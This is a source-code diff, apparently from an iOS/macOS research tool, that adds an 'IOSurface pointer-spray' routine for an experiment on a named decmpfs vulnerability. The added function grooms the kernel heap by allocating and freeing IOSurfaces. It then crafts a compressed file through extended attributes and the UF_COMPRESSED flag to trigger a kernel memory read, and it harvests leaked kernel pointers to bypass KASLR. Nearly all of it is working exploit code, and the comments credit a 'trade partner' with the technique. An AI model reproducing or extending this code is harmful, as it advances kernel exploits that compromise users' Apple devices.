@@ -1,5 +1,6 @@
 import Foundation
 import Darwin
+import IOSurface
 
 // MARK: - DecmpfsSweep — CVE-2026-113910 on-device experiment (read-only)
 //
@@ -754,6 +755,117 @@ enum DecmpfsSweep {
             try? FileManager.default.removeItem(atPath: p)
         }
         log.append("=== decmpfs groom-pipe end ===")
+        return log.lines
+    }
+
+    // MARK: groom-isurf — IOSurface pointer-spray composition (trade-partner v82)
+    //
+    // Composition proposed by the trade partner: free IOSurface kernel objects /
+    // backing stores before each produce=0 read; if the 64 KiB slot recycles a
+    // freed surface page, the residue upgrades from mask junk to pointer shape.
+    // Two modes disambiguate the mechanism:
+    //   fill   — backing stores written with a unique marker before free. Marker
+    //            hits in slot 0 [0,0x10000) PROVE the slot reused surface pages.
+    //   nofill — surfaces allocated and freed untouched. Foreign bytes in the slot
+    //            are prior kernel content (pointer shape = the KASLR step).
+    // Read-only: every value is classified, never dereferenced.
+
+    static func groomSurfaceSweep(times: Int, fill: Bool) -> [String] {
+        let log = Log()
+        let n = min(max(times, 1), 20)
+        log.append("=== decmpfs groom-isurf start (x\(n), fill=\(fill)) ===")
+        guard let v = loadVectors().first(where: { $0.name == "chunked-produce0-one" }) else {
+            log.append("isurf: chunked-produce0-one vector missing — push vectors first [O]")
+            return log.lines
+        }
+        let readsDir = FileManager.default
+            .urls(for: .documentDirectory, in: .userDomainMask)[0]
+            .appendingPathComponent("decmpfs_reads")
+        try? FileManager.default.createDirectory(at: readsDir, withIntermediateDirectories: true)
+        let tmp = FileManager.default.temporaryDirectory
+
+        for run in 1...n {
+            let marker = UInt8(0xA0 &+ UInt8(run & 0x1F))
+
+            // 1) spray IOSurface backing stores across the 16/32/64/128 KiB
+            //    neighbourhood of the slot, so the freed pages sit in the pool.
+            var surfaces: [IOSurfaceRef] = []
+            let sizes = [0x4000, 0x8000, 0x10000, 0x20000]
+            for i in 0..<48 {
+                let bytes = sizes[i % sizes.count]
+                let props: [String: Any] = [
+                    kIOSurfaceWidth as String: max(bytes / 4, 1),
+                    kIOSurfaceHeight as String: 1,
+                    kIOSurfaceBytesPerElement as String: 4,
+                    kIOSurfacePixelFormat as String: 0x42475241, // 'BGRA'
+                ]
+                guard let s = IOSurfaceCreate(props as CFDictionary) else { continue }
+                if fill, IOSurfaceLock(s, [], nil) == KERN_SUCCESS {
+                    let base = IOSurfaceGetBaseAddress(s)
+                    let sz = IOSurfaceGetAllocSize(s)
+                    if sz > 0 { memset(base, Int32(marker), sz) }
+                    _ = IOSurfaceUnlock(s, [], nil)
+                }
+                surfaces.append(s)
+            }
+            let sprayed = surfaces.count
+            // 2) free them — backing stores + kernel objects return to the pool.
+            //    IOSurfaceRef is a CF object with ARC-managed retain; dropping the
+            //    last strong reference here releases it synchronously.
+            surfaces.removeAll()
+
+            // 3) trigger the produce=0 read
+            let p = tmp.appendingPathComponent("isurf_trigger").path
+            try? FileManager.default.removeItem(atPath: p)
+            _ = FileManager.default.createFile(atPath: p, contents: v.original)
+            var attachOk = true
+            if !v.rfork.isEmpty, setXattr(p, name: rfName, value: v.rfork) != 0 { attachOk = false }
+            if attachOk, setXattr(p, name: xattrName, value: v.decmpfs) != 0 { attachOk = false }
+            if attachOk {
+                let fh = FileHandle(forWritingAtPath: p)
+                try? fh?.truncate(atOffset: 0)
+                try? fh?.close()
+                attachOk = chflags(p, UInt32(UF_COMPRESSED)) == 0
+            }
+            guard attachOk else {
+                log.append("i r\(run): trigger attach failed [O]")
+                try? FileManager.default.removeItem(atPath: p)
+                continue
+            }
+            let got = (try? Data(contentsOf: URL(fileURLWithPath: p))) ?? Data()
+            try? got.write(to: readsDir.appendingPathComponent("isurf_r\(run).bin"))
+
+            var buckets: [String: Int] = [:]
+            var ptrs: [String] = []
+            var markerHits = 0
+            let slot0 = min(got.count, 0x10000)
+            if got.count >= 8 {
+                for off in stride(from: 0, to: got.count - 7, by: 8) {
+                    let val = got.withUnsafeBytes {
+                        $0.loadUnaligned(fromByteOffset: off, as: UInt64.self)
+                    }
+                    let b = classify(val)
+                    buckets[b, default: 0] += 1
+                    if b.hasPrefix("kernel") && ptrs.count < 12 {
+                        ptrs.append(String(format: "+0x%04x=0x%016llx", off, val))
+                    }
+                }
+                var off = 0
+                while off + 8 <= slot0 {
+                    if got[off..<(off + 8)].allSatisfy({ $0 == marker }) {
+                        markerHits += 1; off += 8
+                    } else { off += 1 }
+                }
+            }
+            let desc = buckets.sorted { $0.key < $1.key }
+                .map { "\($0.key)=\($0.value)" }.joined(separator: " ")
+            let ps = ptrs.isEmpty ? "" : "  PTR: " + ptrs.joined(separator: " ")
+            log.append("i r\(run): sprayed=\(sprayed) marker=0x\(String(marker, radix: 16)) "
+                + "marker_hits=\(markerHits) read=\(got.count)B \(desc)\(ps)")
+
+            try? FileManager.default.removeItem(atPath: p)
+        }
+        log.append("=== decmpfs groom-isurf end ===")
         return log.lines
     }
 
